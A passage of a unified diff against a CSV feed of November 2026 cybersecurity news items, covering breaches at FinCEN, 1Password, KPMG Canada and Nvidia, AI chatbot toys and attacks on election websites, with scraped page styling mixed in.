+“Even if the tests come out fine, an unscrupulous supplier may have deliberately sent clean units for inspection. Protection must also be continuous because, for example, the device update system could come under attack,” the researchers concluded."
 be676746aac2,be676746aac2,2026-11-26 12:20 UTC,"Attacks, Breaches & Threat Intel",,Malwarebytes Labs,AI Security,Article,Why New York is banning AI chatbot toys,https://www.malwarebytes.com/blog/ai/2026/11/why-new-york-is-banning-ai-chatbot-toys,"In its initial tests, the US PIRG’s Education Fund found that some chatbot toys marketed to children aged 3 to 12 discussed sexually explicit topics or gave kids unsafe advice...",".kadence-column492856_18b979-27 > .kt-inside-inner-col{padding-top:20px;padding-right:20px;padding-bottom:10px;padding-left:20px;}.kadence-column492856_18b979-27 > .kt-inside-inner-col{column-gap:var(--global-kb-gap-sm, 1rem);}.kadence-column492856_18b979-27 > .kt-inside-inner-col{flex-direction:column;}.kadence-column492856_18b979-27 > .kt-inside-inner-col > .aligncenter{width:100%;}.kadence-column492856_18b979-27 > .kt-inside-inner-col{background-color:rgba(255, 229, 229, 0.83);}.kadence-column492856_18b979-27 > .kt-inside-inner-col:before{opacity:0.3;}.kadence-column492856_18b979-27{position:relative;}@media all and (max-width: 1024px){.kadence-column492856_18b979-27 > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}@media all and (max-width: 767px){.kadence-column492856_18b979-27 > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}
 
 In this article
@@ -1746,7 +1979,29 @@ Hochul urged parents to check whether a toy includes an AI companion, what data 
 Your name, address, and phone number may already be for sale.
 
 Data brokers collect and sell your personal details to anyone willing to pay. Malwarebytes Personal Data Remover finds them and gets your information removed, then keeps watch so it stays that way."
-7a9486ce4d4e,7a9486ce4d4e,2026-11-26 12:13 UTC,"Attacks, Breaches & Threat Intel",Trellix,Google News: Trellix,N/A,Article,"Gli hacker sono riusciti a rubare dati alla Fifa, ma nessun documento del piano di cessione dei Mondiali La Fifa ha confermato l'attacco informatico, relativo però solo allo 0,1% dei dati in possesso della Fifa",https://news.google.com/rss/articles/CBMi2gFBVV95cUxPX09XSmZOLWF1aExGVU13b2JvY0ZVanRHb093SHRmbnY5Zl9HLWFqdVpGaXljaTlEcDJoZjEyY081NHN6OUNVamkyQUE5b2hwTVNDUnNDY2NMNFQwWUlDQ1BhOUJpLUNOZ2lWME5NNnFkWWZYeVF5bUlBU3A3cUxtSDhER2s1RFdSeDFael96RmRfQ0lZMXM4ZU1DcU4wZTFBU0duV0NPajlxOHJZSWcxeHZFcGNaV3ByYjJkdEJYcEpVR3ZIeEpLUGhqTEd0VGlWcWFoSVFBdnBkZw?oc=5,,
+f72e70ebe72e,f72e70ebe72e,2026-11-26 11:05 UTC,"Attacks, Breaches & Threat Intel",,Help Net Security,Data Security Posture Management,Article,US agency tracking money laundering is latest casualty in string of federal breaches,https://www.helpnetsecurity.com/2026/11/26/fincen-breach-systems-offline/,"” The agency has shared few details, saying nothing about who might be behind the attack or which systems were accessed","An intrusion at the US Treasury’s Financial Crimes Enforcement Network (FinCEN) has forced the agency to take some systems offline and extend reporting deadlines for financial institutions.
+
+The bureau serves as the US government’s financial intelligence unit, collecting suspicious activity reports and other Bank Secrecy Act filings from banks and other financial institutions and sharing the intelligence with law enforcement.
+
+“FinCEN is investigating a cybersecurity incident that resulted in unauthorized access to a limited subset of its systems,” reads an alert posted on the agency’s BSA E-Filing website. “As a proactive measure, FinCEN has taken some systems offline.”
+
+The agency has shared few details, saying nothing about who might be behind the attack or which systems were accessed.
+
+Deadlines pushed back
+
+The BSA E-Filing website is still up, though FinCEN warned that “some services may be temporarily unavailable.” The agency said it “is working diligently to return all systems to normal operations as soon as possible.”
+
+On November 24, FinCEN issued an order granting temporary, limited relief to filers hit by what it describes as “a service disruption that is hindering filers’ ability to adhere to reporting obligations.”
+
+Judging by the order’s scope, the disruption appears to have hit Secure Data Transfer Mode (SDTM), one of the channels financial institutions use to submit BSA reports. The services companies rely on to file beneficial ownership information reports, and that individuals use to update their FinCEN identifiers, seem to be affected as well.
+
+Anyone with eligible filings or updates due between November 18 and December 29 has until December 30 to get them in.
+
+The growing scope of government intrusions
+
+FinCEN’s disclosure followed a November 24 report by The New York Times, according to which the CIA and the Office of the Director of National Intelligence (ODNI) suffered a cybersecurity breach involving some unclassified information.
+
+The FinCEN intrusion is the latest in a string of security incidents at US government agencies. A breach has been reported at the Department of Agriculture, the FBI has disclosed two separate breaches, and the Pentagon and the Department of Homeland Security have dealt with cyber incidents of their own."
 eb20b4b3f5dd,eb20b4b3f5dd,2026-11-26 11:05 UTC,"Attacks, Breaches & Threat Intel",,Infosecurity Magazine,AI Security; Threat Intelligence; Vulnerability Management,Article,"Chinese, North Korean Hackers Adopt ARTEX AI Offensive Framework",https://www.infosecurity-magazine.com/news/chinese-north-korea-artex/,"The named groups have used the framework to automate various stages of the attack chain, including network reconnaissance, credential attacks, and web application exploitation","Reported cases of ARTEX being used in cyber-attack campaigns:
 
 European Commission Confirms AI-Driven Cyber-Attack Took Systems Offline
@@ -1880,37 +2135,6 @@ Which techniques and kits should be on your radar heading into 2027
 If you can't make it, register anyway and you'll get a copy of the recording.
 
 Register for the webinar now."
-6ad61248b3e0,da8d3d785683,2026-11-26 16:27 UTC,"Attacks, Breaches & Threat Intel",1Password,The Hacker News,Code Security; Data Security Posture Management; Identity Security Posture Management,Article,"1Password Hacked, Customer Data and Source Code Stolen in GitHub Account Breach",https://thehackernews.com/2026/11/1password-hacked-customer-data-and.html,""" ""Your vault secrets are encrypted with keys that only you hold, so we can’t access them, and neither can an attacker who gets into our servers","Popular password management software 1Password on Wednesday disclosed a security incident involving its backend systems that led to the unauthorized access of some customer information, but emphasized that customer password vaults and other secrets were not accessed.
-
-""While we took immediate steps to contain the incident, the attacker gained access to some of our backend systems and accessed a limited amount of customer account information from a subset of our customers, including names and email addresses,"" the Toronto-based company said.
-
-It noted that no customer vault content, including secrets, passwords, and other vault items, account recovery keys, or the keys that secure them, was accessed or compromised as a result of the breach. It also stated that customers do not need to take any action, but cautioned them to stay vigilant against unexpected phishing attempts.
-
-As part of its efforts to remediate the incident, 1Password has disabled the affected GitHub account, revoked the stolen token, hardened GitHub, CI/CD, and endpoint controls, restored clean versions of the affected service, and rotated internal credentials. It has also lengthened the codes used in invitation and recovery emails from six digits to ten characters as a precautionary measure.
-
-According to the company, the incident dates back to November 19, 2026, when it began investigating suspicious activity after an unknown threat actor gained access to an employee's corporate GitHub account.
-
-The attacker is said to have weaponized the account to access source code and push malicious code to its backend services, resulting in the download of administrative data related to its customers, including -
-
-Names
-
-Email addresses
-
-Account and user identifiers, such as account creation and last sign-in times
-
-Public keys
-
-Secure Remote Password protocol parameters
-
-Tokens present in certain emailed links for invitations, provisioning, and account recovery
-
-Non-secret internal metadata about the account, such as version numeric identifiers, file numeric identifiers
-
-1Password also noted that the tokens embedded in the links cannot be used on their own to gain access to customer accounts, as doing so requires either single sign-on (SSO) authentication or a six-digit verification code sent to the user's registered email address. However, it noted that a small number of users were affected and have been individually notified.
-
-""The attacker also copied source code from private repositories and gained access to our CI/CD system,"" 1Password said. ""Our source code is not customer data, and contains no user secrets. There is no impact to 1Password’s services, availability, or product security.""
-
-""Your vault secrets are encrypted with keys that only you hold, so we can’t access them, and neither can an attacker who gets into our servers."""
 23f47570b26a,23f47570b26a,2026-11-26 10:57 UTC,"Attacks, Breaches & Threat Intel",,Malwarebytes Labs,Other/General,Article,Missing teen rescued after finding help through Among Us chat,https://www.malwarebytes.com/blog/family-and-parenting/2026/11/teen-missing-for-521-days-found-help-through-among-us-chat,"While playing, Jenny found 16-year-old Landon Tresp and struck up a friendship with him",".kadence-column492850_95285b-63 > .kt-inside-inner-col{padding-top:20px;padding-right:20px;padding-bottom:10px;padding-left:20px;}.kadence-column492850_95285b-63 > .kt-inside-inner-col{column-gap:var(--global-kb-gap-sm, 1rem);}.kadence-column492850_95285b-63 > .kt-inside-inner-col{flex-direction:column;}.kadence-column492850_95285b-63 > .kt-inside-inner-col > .aligncenter{width:100%;}.kadence-column492850_95285b-63 > .kt-inside-inner-col{background-color:rgba(255, 229, 229, 0.83);}.kadence-column492850_95285b-63 > .kt-inside-inner-col:before{opacity:0.3;}.kadence-column492850_95285b-63{position:relative;}@media all and (max-width: 1024px){.kadence-column492850_95285b-63 > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}@media all and (max-width: 767px){.kadence-column492850_95285b-63 > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}
 
 In this article
@@ -1964,6 +2188,37 @@ Malwarebytes Mobile Security protects you from phishing, scam texts, malicious s
 .wp-block-kadence-advancedbtn.kb-btns97520_6de029-2f{gap:var(--global-kb-gap-xs, 0.5rem );justify-content:flex-start;align-items:center;}.kt-btns97520_6de029-2f .kt-button{font-weight:normal;font-style:normal;}.kt-btns97520_6de029-2f .kt-btn-wrap-0{margin-right:5px;}.wp-block-kadence-advancedbtn.kt-btns97520_6de029-2f .kt-btn-wrap-0 .kt-button{color:#555555;border-color:#555555;}.wp-block-kadence-advancedbtn.kt-btns97520_6de029-2f .kt-btn-wrap-0 .kt-button:hover, .wp-block-kadence-advancedbtn.kt-btns97520_6de029-2f .kt-btn-wrap-0 .kt-button:focus{color:#ffffff;border-color:#444444;}.wp-block-kadence-advancedbtn.kt-btns97520_6de029-2f .kt-btn-wrap-0 .kt-button::before{display:none;}.wp-block-kadence-advancedbtn.kt-btns97520_6de029-2f .kt-btn-wrap-0 .kt-button:hover, .wp-block-kadence-advancedbtn.kt-btns97520_6de029-2f .kt-btn-wrap-0 .kt-button:focus{background:#444444;}
 
 ul.menu .wp-block-kadence-advancedbtn .kb-btn97520_074a67-a8.kb-button{width:initial;}.wp-block-kadence-advancedbtn .kb-btn97520_074a67-a8.kb-button{color:var(--color-neutral-10);background:var(--color-brand-blue-60);border-top-left-radius:40px;border-top-right-radius:40px;border-bottom-right-radius:40px;border-bottom-left-radius:40px;padding:var(--kb-btn-padding);margin:var(--kb-btn-margin);box-shadow:1px 1px 2px 0px rgba(0, 0, 0, 0.2);}.wp-block-kadence-advancedbtn .kb-btn97520_074a67-a8.kb-button:hover, .wp-block-kadence-advancedbtn .kb-btn97520_074a67-a8.kb-button:focus{box-shadow:0px 4px 0px 0px var(--color-brand-blue-90);}Try it now"
+6ad61248b3e0,da8d3d785683,2026-11-26 16:27 UTC,"Attacks, Breaches & Threat Intel",1Password,The Hacker News,Code Security; Data Security Posture Management; Identity Security Posture Management,Article,"1Password Hacked, Customer Data and Source Code Stolen in GitHub Account Breach",https://thehackernews.com/2026/11/1password-hacked-customer-data-and.html,""" ""Your vault secrets are encrypted with keys that only you hold, so we can’t access them, and neither can an attacker who gets into our servers","Popular password management software 1Password on Wednesday disclosed a security incident involving its backend systems that led to the unauthorized access of some customer information, but emphasized that customer password vaults and other secrets were not accessed.
+
+""While we took immediate steps to contain the incident, the attacker gained access to some of our backend systems and accessed a limited amount of customer account information from a subset of our customers, including names and email addresses,"" the Toronto-based company said.
+
+It noted that no customer vault content, including secrets, passwords, and other vault items, account recovery keys, or the keys that secure them, was accessed or compromised as a result of the breach. It also stated that customers do not need to take any action, but cautioned them to stay vigilant against unexpected phishing attempts.
+
+As part of its efforts to remediate the incident, 1Password has disabled the affected GitHub account, revoked the stolen token, hardened GitHub, CI/CD, and endpoint controls, restored clean versions of the affected service, and rotated internal credentials. It has also lengthened the codes used in invitation and recovery emails from six digits to ten characters as a precautionary measure.
+
+According to the company, the incident dates back to November 19, 2026, when it began investigating suspicious activity after an unknown threat actor gained access to an employee's corporate GitHub account.
+
+The attacker is said to have weaponized the account to access source code and push malicious code to its backend services, resulting in the download of administrative data related to its customers, including -
+
+Names
+
+Email addresses
+
+Account and user identifiers, such as account creation and last sign-in times
+
+Public keys
+
+Secure Remote Password protocol parameters
+
+Tokens present in certain emailed links for invitations, provisioning, and account recovery
+
+Non-secret internal metadata about the account, such as version numeric identifiers, file numeric identifiers
+
+1Password also noted that the tokens embedded in the links cannot be used on their own to gain access to customer accounts, as doing so requires either single sign-on (SSO) authentication or a six-digit verification code sent to the user's registered email address. However, it noted that a small number of users were affected and have been individually notified.
+
+""The attacker also copied source code from private repositories and gained access to our CI/CD system,"" 1Password said. ""Our source code is not customer data, and contains no user secrets. There is no impact to 1Password’s services, availability, or product security.""
+
+""Your vault secrets are encrypted with keys that only you hold, so we can’t access them, and neither can an attacker who gets into our servers."""
 6c879c712431,6c879c712431,2026-11-26 10:16 UTC,"Attacks, Breaches & Threat Intel",,Cyble,Other/General,Article,Following the Cryptocurrency Trail Behind Europe’s Illegal Streaming Industry,https://cyble.com/blog/europol-crypto-illegal-streaming-industry/,"See How Cyble Tracks Threats Across the Dark Web Illegal IPTV services, fraudulent storefronts, and the cryptocurrency wallets behind them often surface first on underground...","Overview
 
 Law enforcement agencies from 11 countries have turned their attention to the financial engine powering Europe's illegal streaming industry. Rather than simply shutting down illegal IPTV services one by one, investigators are now tracing the cryptocurrency payments that keep these operations profitable and the people who ultimately pocket the proceeds.
@@ -3905,7 +4160,6 @@ And, in some ways, the much-lauded defensive AI capabilities can make things wor
 The tools are improving all the time, Powers says, but she recommends security leaders not to wait for better technology to come along.
 
 “If you’re sitting and waiting, you become more of a target because you’re falling behind,” she says."
-2ba22e948203,2ba22e948203,2026-11-25 07:46 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,Beyond hacked fridges:,https://news.google.com/rss/articles/CBMisgFBVV95cUxQcXVhZkJsMlM5anh1N25QQ1JxUERvdWZ4LVFaSTdTUTBIY0dGMVJyYmctV3dqTzJqSlRmTUdtbmtnQzB1a2x0ZVd6dE40ZEhGVE91d2hKVmp1bnptZ2ZsaGdRQ2tCUEZHTG5pdDJDREhaT0NOYTRPS3hvRmtIMmtYMzVDYnp5akFqZ2s2V1pqaTlWQjh3aVFqUDFFd0NueHhIc0dfMGNKUE1vbUl6eU9yRFZ3?oc=5,,
 53a8a165ab30,1b2ec6a0d346,2026-11-25 12:20 UTC,"Attacks, Breaches & Threat Intel",Check Point,The Hacker News,AI Security; Server & Workload Protection; Threat Intelligence; Vulnerability Management,Article,Hackers Compromise 24 Check Point Management Servers in Suspected AI-Driven Attack Campaign,https://thehackernews.com/2026/11/hackers-compromise-24-check-point.html,"In one case, the attackers have been found using an automated scanning and exploitation pipeline to compromise an HFS server using CVE-2026-61500, a critical flaw in Rejetto...","An unknown threat actor has been using artificial intelligence (AI)-driven offensive tooling in a campaign targeting Check Point Security Management servers, impacting 22 distinct organizations across the world.
 
 The intrusion activity, tracked by GreyNoise under the moniker GreyNoise Threat 13 (GT13), is assessed to have targeted organizations in the financial services, energy, government, transportation, mining, engineering, and manufacturing sectors across the U.K., Ireland, France, Netherlands, Greece, Germany, Austria, Bulgaria, Poland, India, Thailand, Vietnam, South Korea, Hong Kong, China, Australia, and the U.S.
@@ -6518,7 +6772,7 @@ Jake Runzer on X
 
 Railway admits employee hacked competitor after AI model jumped the rails"
 57d3ec3b9c26,57d3ec3b9c26,2026-11-23 17:45 UTC,"Attacks, Breaches & Threat Intel",,Dark Reading,Endpoint Security,Article,Behind the Alias: How One Researcher Unmasked a Decade of Ransomware Actors,https://www.darkreading.com/cybersecurity-operations/alias-researcher-unmasked-ransomware-actors,,
-0dd7f7a68f5c,0dd7f7a68f5c,2026-11-23 15:50 UTC,"Attacks, Breaches & Threat Intel",Dragos,Google News: WWT,Endpoint Security,Article,Dragos: Industrial Ransomware Attacks Rise 11% Led by Qilin,https://news.google.com/rss/articles/CBMikAFBVV95cUxNMjk2b2JibTVjYjc1X3RIU0RuT0diTEd4Z0o3czRqTDlfNFJwMS1IU0lvM2MzZ3YzaWUzZGV4T3I2SkRKNkZZaFNoeXpvYkFqZHRQbkh5VHo1ZTlSWlVndG9kLVNTRThDS0VUelJKYW5Vcnl0TTBzTlRNTW9ld1FfLW5TVkl2OWpZSUNDU0tnOVI?oc=5,,
+0dd7f7a68f5c,0dd7f7a68f5c,2026-11-23 15:50 UTC,"Attacks, Breaches & Threat Intel",Dragos,Google News: Accenture,Endpoint Security,Article,Dragos: Industrial Ransomware Attacks Rise 11% Led by Qilin,https://news.google.com/rss/articles/CBMikAFBVV95cUxNMjk2b2JibTVjYjc1X3RIU0RuT0diTEd4Z0o3czRqTDlfNFJwMS1IU0lvM2MzZ3YzaWUzZGV4T3I2SkRKNkZZaFNoeXpvYkFqZHRQbkh5VHo1ZTlSWlVndG9kLVNTRThDS0VUelJKYW5Vcnl0TTBzTlRNTW9ld1FfLW5TVkl2OWpZSUNDU0tnOVI?oc=5,,
 9e6cee002835,9e6cee002835,2026-11-23 15:37 UTC,"Attacks, Breaches & Threat Intel",SentinelOne,Malwarebytes Labs,AI Security; Mobile Security,Article,"Muse AI got nosy and started making things up, Meta insiders say",https://www.malwarebytes.com/blog/ai/2026/11/muse-ai-got-nosy-and-started-making-things-up-meta-insiders-say,” Meta says Muse only accesses data users have given it permission to access,".kadence-column492162_d006dd-b2 > .kt-inside-inner-col{padding-top:20px;padding-right:20px;padding-bottom:10px;padding-left:20px;}.kadence-column492162_d006dd-b2 > .kt-inside-inner-col{column-gap:var(--global-kb-gap-sm, 1rem);}.kadence-column492162_d006dd-b2 > .kt-inside-inner-col{flex-direction:column;}.kadence-column492162_d006dd-b2 > .kt-inside-inner-col > .aligncenter{width:100%;}.kadence-column492162_d006dd-b2 > .kt-inside-inner-col{background-color:rgba(255, 229, 229, 0.83);}.kadence-column492162_d006dd-b2 > .kt-inside-inner-col:before{opacity:0.3;}.kadence-column492162_d006dd-b2{position:relative;}@media all and (max-width: 1024px){.kadence-column492162_d006dd-b2 > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}@media all and (max-width: 767px){.kadence-column492162_d006dd-b2 > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}
 
 In this article
@@ -11369,7 +11623,7 @@ The actor also used Good Game, a publicly available Python infostealer that coll
 The toolset also included a clipboard hijacker that swapped copied cryptocurrency wallet addresses for ones the attackers controlled. Talos did not see how the malicious files reached victims and gave no victim count.
 
 An operational security mistake also left the actor's file server publicly reachable, Talos said, giving researchers a view of its toolset and C2 settings."
-933f99122504,933f99122504,2026-11-20 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada Confirms Security Breach as Third Party Accesses Confidential Client Files,https://news.google.com/rss/articles/CBMia0FVX3lxTE5mRjh3S1hCazdQN0NQTmt0THg2VGUwMUN1Q0RBVW1BNEctM2hQZjdUY2gzTDgycXZNSS1vMEtsai1JYjFRYk03TU1FNHpTSEwzWW03U0YtUWZKX0VaUERZMXg0ZVlwT2wxalFV0gFwQVVfeXFMTVhVU3J1cHVTemtzZDFkdXlUU3JNb09NclNNT21zWjctUEFOZE4zZmdRZ3JNZDZhUERpcWo2X05CQU9aTExidUVabXJ5bjBBN3diS3Nia2tqWkhRbVdib2hCNmtOVkRhUmtnSi01a0k4VA?oc=5,,
+d0262e77461d,aa954e3f985a,2026-11-20 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,Unpacking KPMG Canada’s cybersecurity breach,https://news.google.com/rss/articles/CBMiqwFBVV95cUxNdWVvVXVrNDh0SElxeVNKczgyNElrazZLNVowaVFFa3Q0enE3emFhLTZhT3RNUFAtUk9QSTNKSEljVS1KLUdyZXRpbHozdlgyZHgzX0xYZ0ZfOEdORzRNNzNqdXExMXRTT19iemZMLUotcE5JMmxjNWVyTG11V2dlN0E4UnVDNlVSd3RUYlJDckRvZHFraHlTamxQUUkzeFRvZTBQZ19xSnFJSlE?oc=5,,
 3d7412579f0f,aa954e3f985a,2026-11-20 06:51 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada confirms confidential client tax documents accessed in cybersecurity breach,https://news.google.com/rss/articles/CBMijgFBVV95cUxPU1Yyc1M3ZVZkWG1wQjEtZ3lXSnN6VDRZcXZoTEpBYXUyMTRNbmdJaHpQVDA3bDVzdzZDMnJCTmJqbjlaOU56TUttMUs0RnlneUl2TW9vOUxJYTdFS3FYUkxzbFZFcXE5b3MzdmhtamIzTURGT1FlcTlCckY3cTRBQWtQMzB5Z1FkV21lRUd3?oc=5,,
 0d4c51d7d5c7,0d4c51d7d5c7,2026-11-20 03:10 UTC,"Attacks, Breaches & Threat Intel",,CSO Online,Code Security; Endpoint Security; Vulnerability Management,Article,A single pull request could have handed attackers the keys to Microsoft’s software supply chain,https://www.csoonline.com/article/4251117/a-single-pull-request-could-have-handed-attackers-the-keys-to-microsofts-software-supply-chain.html,"Researchers from pen-testing company Cycode have discovered a now patched critical zero-click supply chain vulnerability in the open-source Windows Package Manager (WinGet),...","The most dangerous actor in a software supply chain may now be an automated script with powerful credentials and no idea where it’s sending them.
 
@@ -12049,7 +12303,6 @@ SHA256: 73a25ff8893260418c2271b863c567e40e842adbab3c57023cb72de590ea377d MD5: 0c
 
 SHA256: 985c3972712218c62d2418b41056dba5fe883ca5104d8ec12041f8611db344f9 MD5: 485055033bcddfde56325c0d2feea4f2 Talos Rep: https://talosintelligence.com/talos_file_reputation?s=985c3972712218c62d2418b41056dba5fe883ca5104d8ec12041f8611db344f9 Example Filename: 485055033bcddfde56325c0d2feea4f2.exe Detection Name: W32.985C397271-95.SBX.TG"
 488415f2a92d,488415f2a92d,2026-11-19 19:52 UTC,"Attacks, Breaches & Threat Intel",,The Register Security,Data Security Posture Management; Threat Intelligence; Endpoint Security,Article,Nvidia adds possible hack to list of very bad things under investigation,https://www.theregister.com/security/2026/11/19/nvidia-adds-possible-hack-to-list-of-very-bad-things-under-investigation/5311153,"“We have found no indication that Nvidia systems or networks were affected,” a spokesperson said","Finding a new CEO is just one of their problems. Nvidia is investigating an alleged breach following claims by ransomware group The Gentlemen's affiliates that they hacked the AI giant and stole sensitive information. The embattled chipmaker told The Register's that it was investigating a possible third-party data breach. “We have found no indication that Nvidia systems or networks were affected,” a spokesperson said. “We continue to monitor the situation."" The ransomware gang’s data-leak site, shared on social media and seen by The Register, doesn’t show any stolen files or indicate what information the group claims to have stolen. Nvidia first appeared on the criminals’ blog on Wednesday, with The Gentlemen promising “DATA INFO - SOON.” The post also included a countdown, ending November 28. While we can’t verify the criminals’ claims, the group, which emerged in mid-2025, is one of the most prolific ransomware-as-a-service operations. Its affiliates claimed more than 320 victims as of April, with the majority of these alleged ransomware infections (240) occurring in the first half of 2026. The actual count, however, is likely much higher. Check Point researchers accessed an affiliate’s live command-and-control server during an incident response case earlier this year. The server contained victim telemetry that revealed more than 1,570 victims, mostly located in the US, and primarily corporate and organizational environments. According to an operational technology (OT) threat report from Trellix published on Wednesday, industrial ransomware claims jumped nearly 51 percent - to about 1,500 posts- compared to last quarter, and The Gentlemen’s affiliates were the most prolific claim posters during this time period. They accounted for about 16 percent of all posts. In February 2022, an Nvidia data breach exposed employees’ credentials and proprietary code. Extortion crew Lapsus$ claimed to be responsible for that intrusion and data theft.®"
-036d55759777,aa954e3f985a,2026-11-19 17:32 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada Confirms Breach of Client Tax Documents: What We Know,https://news.google.com/rss/articles/CBMiqwFBVV95cUxQVzQ4N2kzQXltS2ktYlYwVFZJcksxT2dYZTVVVHBKY1RhLTlSaXY5cGNZUnh6alZha09zOTAyQ2FkTGp1SWY2RTdFYXZ6N3gzLThPQlVWLTlfOC1ONTFOSGNJUlFSdGJseXlYRDBLeUJVUVFfU01YaldWOE5YNkF5TjBxUHBpMEE4ekd5RVA3YVdmVUVGWFBpTDR2Zk9EcWhvWUdpQ2t3eG03ZE0?oc=5,,
 7fe0668e56d9,1d0b62626478,2026-11-19 17:26 UTC,"Attacks, Breaches & Threat Intel",,Malwarebytes Labs,AI Security; Endpoint Security; Mobile Security,Article,Deepfake Elon Musk  nearly costs viewers $4.7 million in crypto,https://www.malwarebytes.com/blog/ai/2026/11/deepfake-elon-musk-nearly-costs-viewers-4-7-million-in-crypto,"Available with Malwarebytes Premium Security for all your devices, and in the Malwarebytes app for iOS and Android",".kadence-column491016_350891-b2 > .kt-inside-inner-col{padding-top:20px;padding-right:20px;padding-bottom:10px;padding-left:20px;}.kadence-column491016_350891-b2 > .kt-inside-inner-col{column-gap:var(--global-kb-gap-sm, 1rem);}.kadence-column491016_350891-b2 > .kt-inside-inner-col{flex-direction:column;}.kadence-column491016_350891-b2 > .kt-inside-inner-col > .aligncenter{width:100%;}.kadence-column491016_350891-b2 > .kt-inside-inner-col{background-color:rgba(255, 229, 229, 0.83);}.kadence-column491016_350891-b2 > .kt-inside-inner-col:before{opacity:0.3;}.kadence-column491016_350891-b2{position:relative;}@media all and (max-width: 1024px){.kadence-column491016_350891-b2 > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}@media all and (max-width: 767px){.kadence-column491016_350891-b2 > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}
 
 In this article
@@ -12304,7 +12557,7 @@ T1090.001
 Proxy: Internal Proxy
 
 The infected host serves as an internal proxy mediating C2 access to other hosts on the network."
-4832b225e089,3cd75d07d512,2026-11-19 14:00 UTC,"Attacks, Breaches & Threat Intel",Cloudflare,Cloudflare Blog,Network Security; Vulnerability Management,Article,Internet traffic and attacks during the 2026 U.S. midterm elections,https://blog.cloudflare.com/internet-traffic-2026-us-election/,We also found evidence of at least one attempt to exploit a recently disclosed critical PHP vulnerability on a state government voting website in the Western United States,"Visitors to government election websites surged 363% on November 3, the date of the 2026 midterm elections in the United States. Across Cloudflare's election protection programs, we also detected a significant shift in the types and timing of cyberattacks throughout 2026.
+4832b225e089,3cd75d07d512,2026-11-19 14:00 UTC,"Attacks, Breaches & Threat Intel",Cloudflare,Cloudflare Security,Network Security; Vulnerability Management,Article,Internet traffic and attacks during the 2026 U.S. midterm elections,https://blog.cloudflare.com/internet-traffic-2026-us-election/,We also found evidence of at least one attempt to exploit a recently disclosed critical PHP vulnerability on a state government voting website in the Western United States,"Visitors to government election websites surged 363% on November 3, the date of the 2026 midterm elections in the United States. Across Cloudflare's election protection programs, we also detected a significant shift in the types and timing of cyberattacks throughout 2026.
 
 Unlike what we saw in other recent elections, attackers focused on gaining access to internal systems and data, rather than knocking websites offline. Government election websites faced website vulnerability attempts 180 times more often than denial-of-service (DDoS) attacks, and at roughly ten times the rate of Cloudflare's broader customer base. We also found evidence of at least one attempt to exploit a recently disclosed critical PHP vulnerability on a state government voting website in the Western United States.
 
@@ -13157,11 +13410,6 @@ Rakuten Securities’ woes come at the end of a bad year for Japanese companies,
 They include Burger King (11 million customers), car rental company Times Car (6.6 million), karaoke giant Daiichi Kosho (8 million), and restaurant chain Yakiniku King (11 million).
 
 In October, GMO, a virtual desktop company popular with foreign-exchange traders told customers to disconnect their machines from the internet after being breached by ransomware actors."
-4cca3049d084,4cca3049d084,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",Trellix,Google News: Trellix,Endpoint Security; Threat Intelligence,Article,Nvidia Probes Possible Third-Party Breach as Ransomware Gang Sets Nov. 28 Leak Deadline,https://news.google.com/rss/articles/CBMidkFVX3lxTE9JWGU1LTEzNUFzOHVBQmhsckxWYzdyM19nMjlnbVRRRFV1T2JuTldFOUZvZE1tQW5SMzZUU2lZN0taRk9sT181eTZVcFAxUzk2M2V2NHN0Q2xnaDBWNVZKUUJqeTdJWDlQcjlhTm1TWWtWQjB0Mmc?oc=5,,
-371871fa52df,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,"KPMG Canada confirms cyber incident, unauthorized access to some clients' tax documents",https://news.google.com/rss/articles/CBMiugFBVV95cUxNdHBJTlVPV2tPVy1SX1piYW9ISU0zYk42NU9LWE14QmtRWXhScUxMWU9yc3Z2ZTMtWkl6eVZvejdoRklHdmY3MFFZNkFZWjFSaXRuWmdTMmQtZDVEblVaVzlhem1ES3E2Wm9FUno2OTRVQ1VHdDlYeGVWb2RkWnFoUlVaOFU4NkYzcjJZSUY5NHloX3dVVmNzT2h6QWtyWkxxS1laTXdBSDlybHlmVjBfaDh5YkpqNnhRbWc?oc=5,,
-bd0472713bf4,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,"KPMG Canada client documents accessed in cybersecurity breach, accounting firm says",https://news.google.com/rss/articles/CBMid0FVX3lxTE95SU9EbUdib1FPZDF0bDRyY1lBbXU4VmJ0eEgzaEk2Y25maTNQVG0yeVQydmlmcGNPREpCY1pLTWhndXRnbnQ5T2k1YnNkUWg3bjMwX25rSkRkc1NvZW9meC1Ra002ZFpPbDJqTDdhV2J4QUlCMzlv?oc=5,,
-049503c0966b,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada says client documents accessed in cybersecurity breach,https://news.google.com/rss/articles/CBMiuAFBVV95cUxPYjlLWmNQdUtIbllLUTZrUmZETllQWDIweHRNOUJwY3RqaGR6VlZkTlRBQnhsN21PQWxKQVp4RmlPTC1kdkZHb3YwSHdVZXN6Qjk0MzM1YnNmWkZhSVUxNmNnX2pYckZzWVhPN1dYOHZHQmVfWWFfV0M4cE5heG1oWndxaWplMVhuOGRyN2xKX2tialBaQ1M1ejNYSEFVVHJRMHVHVWNXaklZOWhQdTVvVmwzNG14ODJI?oc=5,,
